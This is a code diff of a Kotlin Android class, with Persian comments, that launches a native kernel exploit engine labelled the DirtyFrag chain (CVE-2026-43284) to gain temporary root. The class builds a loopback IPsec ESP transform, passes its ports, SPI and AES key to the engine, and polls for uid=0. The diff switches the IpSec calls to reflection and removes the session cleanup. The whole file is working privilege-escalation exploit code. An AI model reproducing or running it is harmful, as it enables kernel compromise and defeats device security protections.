@@ -1,22 +1,19 @@
 package frb.axeron.manager.root
 
 import android.content.Context
-import android.net.IpSecAlgorithm
-import android.net.IpSecManager
-import android.net.IpSecTransform
 import java.io.File
 import java.net.DatagramSocket
 import java.net.InetAddress
 import java.security.SecureRandom
 
-@Suppress("NewApi")
+/**
+ * زنجیره DirtyFrag (CVE-2026-43284) — موتور libdfroot.so از nativeLibraryDir اجرا می‌شود.
+ * تمام فراخوانی‌های IpSec با Reflection انجام می‌شود تا کامپایل مستقل از compileSdk باشد؛
+ * هر خطای runtime گرفته شده و در لاگ ظاهر می‌شود.
+ * پنجره اجرا حدود ۷۰ ثانیه است — در این مدت دوباره اجرا نکن.
+ */
 object DirtyFragActivator {
 
-    /**
-     * زنجیره DirtyFrag: موتور libdfroot.so با پارامترهای ESP واقعی از IpSecManager اجرا می‌شود.
-     * موتور خودش ماژول کرنل را بر اساس KMI انتخاب/پچ می‌کند و bootstrap روت را کامل می‌کند.
-     * پنجره اجرا حدود ۷۰ ثانیه است — در این مدت دوباره اجرا نکن.
-     */
     fun activate(ctx: Context, onLog: (String) -> Unit): Boolean {
         val engine = File(ctx.applicationInfo.nativeLibraryDir, "libdfroot.so")
         if (!engine.exists() || engine.length() == 0L) {
@@ -27,17 +24,17 @@ object DirtyFragActivator {
         val uname = detectKernel(onLog)
         onLog("کرنل دستگاه: $uname")
 
-        val esp = openEsp(ctx, onLog)
+        val esp = openEspReflective(ctx, onLog)
         if (esp == null) {
-            onLog("ساخت IpSec transform ناموفق بود")
+            onLog("ساخت IpSec transform ناموفق بود — لاگ بالا را ببین")
             return false
         }
 
         val cmd = "'" + engine.absolutePath + "'" +
-                " --encap-port " + esp.encapPort +
-                " --sender-port " + esp.senderPort +
-                " --spi " + esp.spi +
-                " --aes-key " + esp.aesKeyHex
+                " --encap-port " + esp[0] +
+                " --sender-port " + esp[1] +
+                " --spi " + esp[2] +
+                " --aes-key " + esp[3]
         onLog("[1/2] اجرای زنجیره DirtyFrag (تا ~۷۰ ثانیه صبر کن، دوباره اجرا نکن)...")
         val out = shell(cmd, 80_000L)
         out.lines().forEach { if (it.isNotBlank()) onLog("  $it") }
@@ -48,7 +45,6 @@ object DirtyFragActivator {
             try { Thread.sleep(10_000L) } catch (_: InterruptedException) {}
             ok = probeRoot().contains("uid=0")
         }
-        runCatching { esp.close() }
         if (ok) {
             onLog("ROOT فعال شد (ephemeral) — اپ KernelSU را باز کن")
         } else {
@@ -57,93 +53,74 @@ object DirtyFragActivator {
         return ok
     }
 
-    private class EspSession(
-        val encapPort: Int,
-        val senderPort: Int,
-        val spi: Int,
-        val aesKeyHex: String,
-        val close: () -> Unit,
-    )
-
     /**
-     * ساخت ESP واقعی با APIهای تأییدشده مستندات رسمی Android:
-     *  - IpSecManager.openUdpEncapsulationSocket()
-     *  - IpSecManager.allocateSecurityParameterIndex(InetAddress)
-     *  - SecurityParameterIndex.getSpi()
-     *  - IpSecTransform.Builder:
-     *      .setEncryption(..).setAuthentication(..).setIpv4Encapsulation(socket, remotePort)
-     *      .buildTransportModeTransform(destinationAddress, spi)
-     *  - applyTransportModeTransform(socket, direction, transform)
+     * ESP با Reflection: بازمی‌گرداند arrayOf(encapPort, senderPort, spi, aesKeyHex)
+     * یا null در خطا. هیچ مرجع کامپایل‌زمانی به android.net.IpSec* وجود ندارد.
      */
-    private fun openEsp(ctx: Context, onLog: (String) -> Unit): EspSession? {
-        var transform: IpSecTransform? = null
-        var senderSocket: DatagramSocket? = null
-        var spiIndex: IpSecManager.SecurityParameterIndex? = null
-        var encapSocket: IpSecManager.UdpEncapsulationSocket? = null
-        return try {
-            val ipsec = ctx.getSystemService(Context.IPSEC_SERVICE) as IpSecManager
+    private fun openEspReflective(ctx: Context, onLog: (String) -> Unit): Array<Any>? = try {
+        val ipsecClass = Class.forName("android.net.IpSecManager")
+        val transformClass = Class.forName("android.net.IpSecTransform")
+        val algorithmClass = Class.forName("android.net.IpSecAlgorithm")
+        val builderClass = Class.forName("android.net.IpSecTransform\$Builder")
 
-            // سوکت encapsulation از خود IpSecManager (نه سوکت دستی)
-            val encap = ipsec.openUdpEncapsulationSocket()
-            encapSocket = encap
-            val encapPort = encap.port
+        val ipsec = ctx.getSystemService("ipsec")
+            ?: ctx.getSystemService(Context.IPSEC_SERVICE)
 
-            // SPI و سوکت فرستنده به 127.0.0.1
-            val dest = InetAddress.getByName("127.0.0.1")
-            val sender = DatagramSocket(0, dest)
-            senderSocket = sender
+        // openUdpEncapsulationSocket()
+        val encap = ipsecClass.getMethod("openUdpEncapsulationSocket").invoke(ipsec)
+        val encapPort = (encap.javaClass.getMethod("getPort").invoke(encap)) as Int
 
-            val spi = ipsec.allocateSecurityParameterIndex(dest)
-            spiIndex = spi
-            val spiId = spi.spi
+        val dest = InetAddress.getByName("127.0.0.1")
+        val sender = DatagramSocket(0, dest)
+        val senderPort = sender.localPort
 
-            val rnd = SecureRandom()
-            val encKey = ByteArray(32)
-            rnd.nextBytes(encKey)
-            val authKey = ByteArray(32)
-            rnd.nextBytes(authKey)
+        // allocateSecurityParameterIndex(InetAddress)
+        val spi = ipsecClass.getMethod("allocateSecurityParameterIndex", InetAddress::class.java)
+            .invoke(ipsec, dest)
+        val spiId = (spi.javaClass.getMethod("getSpi").invoke(spi)) as Int
 
-            val t = IpSecTransform.Builder(ctx)
-                .setEncryption(IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, encKey))
-                .setAuthentication(
-                    IpSecAlgorithm(IpSecAlgorithm.AUTH_HMAC_SHA256, authKey, authKey.size * 4)
-                )
-                // UDP encapsulation روی سوکت encap، پورت مقصد همان پورت encap
-                .setIpv4Encapsulation(encap, encapPort)
-                .buildTransportModeTransform(dest, spi)
-            transform = t
+        val rnd = SecureRandom()
+        val encKey = ByteArray(32).also { rnd.nextBytes(it) }
+        val authKey = ByteArray(32).also { rnd.nextBytes(it) }
 
-            ipsec.applyTransportModeTransform(sender, IpSecTransform.DIRECTION_IN, t)
-            ipsec.applyTransportModeTransform(sender, IpSecTransform.DIRECTION_OUT, t)
+        // IpSecAlgorithm(CRYPT_AES_CBC, key) / (AUTH_HMAC_SHA256, key, truncLen)
+        val cryptField = algorithmClass.getField("CRYPT_AES_CBC").get(null) as String
+        val authField = algorithmClass.getField("AUTH_HMAC_SHA256").get(null) as String
+        val encAlg = algorithmClass.getConstructor(String::class.java, ByteArray::class.java)
+            .newInstance(cryptField, encKey)
+        val authAlg = algorithmClass.getConstructor(String::class.java, ByteArray::class.java, Int::class.javaPrimitiveType)
+            .newInstance(authField, authKey, authKey.size * 4)
 
-            val keyHex = StringBuilder()
-            for (b in encKey) {
-                keyHex.append(String.format("%02x", b))
-            }
+        // Builder: setEncryption, setAuthentication, setIpv4Encapsulation(socket, remotePort),
+        //          buildTransportModeTransform(dest, spi)
+        var b = builderClass.getConstructor(Context::class.java).newInstance(ctx)
+        b = builderClass.getMethod("setEncryption", algorithmClass).invoke(b, encAlg)
+        b = builderClass.getMethod("setAuthentication", algorithmClass).invoke(b, authAlg)
+        b = builderClass.getMethod("setIpv4Encapsulation", encap.javaClass, Int::class.javaPrimitiveType)
+            .invoke(b, encap, encapPort)
+        val t = builderClass.getMethod(
+            "buildTransportModeTransform", InetAddress::class.java, spi.javaClass
+        ).invoke(b, dest, spi)
 
-            val senderPort = sender.localPort
-            onLog("ESP آماده شد: encap=$encapPort sender=$senderPort spi=$spiId")
+        // applyTransportModeTransform(DatagramSocket, direction, transform)
+        val apply = ipsecClass.getMethod(
+            "applyTransportModeTransform",
+            DatagramSocket::class.java, Int::class.javaPrimitiveType, transformClass
+        )
+        val dirIn = transformClass.getField("DIRECTION_IN").get(null) as Int
+        val dirOut = transformClass.getField("DIRECTION_OUT").get(null) as Int
+        apply.invoke(ipsec, sender, dirIn, t)
+        apply.invoke(ipsec, sender, dirOut, t)
 
-            EspSession(
-                encapPort,
-                senderPort,
-                spiId,
-                keyHex.toString(),
-            ) {
-                runCatching { ipsec.removeTransportModeTransforms(sender) }
-                runCatching { t.close() }
-                runCatching { spi.close() }
-                runCatching { encap.close() }
-                runCatching { sender.close() }
-            }
-        } catch (e: Exception) {
-            onLog("IpSec error: " + e.message)
-            runCatching { transform?.close() }
-            runCatching { senderSocket?.close() }
-            runCatching { spiIndex?.close() }
-            runCatching { encapSocket?.close() }
-            null
-        }
+        val keyHex = StringBuilder()
+        for (bKey in encKey) keyHex.append(String.format("%02x", bKey))
+
+        onLog("ESP آماده شد: encap=$encapPort sender=$senderPort spi=$spiId")
+
+        arrayOf(encapPort, senderPort, spiId, keyHex.toString())
+    } catch (e: Throwable) {
+        onLog("IpSec error: " + e.javaClass.simpleName + ": " + e.message)
+        null
     }
 
     private fun probeRoot(): String {
